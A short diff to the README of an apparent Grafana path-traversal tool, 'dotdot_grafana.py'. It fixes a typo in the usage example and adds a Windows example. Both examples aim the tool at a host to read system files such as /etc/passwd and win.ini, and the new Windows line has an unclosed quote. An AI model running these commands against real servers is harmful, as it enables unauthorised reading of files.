@@ -19,7 +19,11 @@ python3 dotdot_grafana.py <target> <file-path> [options]
 Example:
 
 ```bash
-python3dotdot_grafana.py 192.0.2.10 /etc/passwd -p 3000 -v
+python3 dotdot_grafana.py -p 3000 -v 192.0.2.10 /etc/passwd
+```
+
+```bash
+python3 dotdot_grafana.py -p 8080 -W -v 192.0.2.11 "C:\Windows\win.ini
 ```
 
 ### Arguments and options
